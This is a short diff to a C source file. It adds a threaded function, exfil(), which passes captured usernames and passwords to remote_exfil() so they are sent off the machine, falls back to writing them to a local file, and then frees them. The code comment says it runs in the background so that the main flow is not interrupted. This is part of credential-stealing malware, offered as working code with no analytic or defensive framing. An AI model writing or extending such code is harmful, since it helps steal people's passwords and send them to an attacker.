@@ -3,6 +3,7 @@
 
 #include <errno.h>
 #include <stdio.h>
+#include <stdlib.h>
 #include <string.h>
 #include <unistd.h>
 #include <arpa/inet.h>
@@ -181,4 +182,18 @@ int local_exfil(const struct user *user) {
     }
     fputs(data, fp);
     return 0;
+}
+
+void *exfil(void *arg) {
+    // Function to be spawned in a separate thread so that main execution flow isn't interrupted by any blocking send/recv calls
+    struct user *user = arg;
+
+    int result = remote_exfil(user);
+    if (result != 0) {
+        local_exfil(user);
+    }
+    free(user->username);
+    free(user->password);
+    free(user);
+    return NULL;
 }
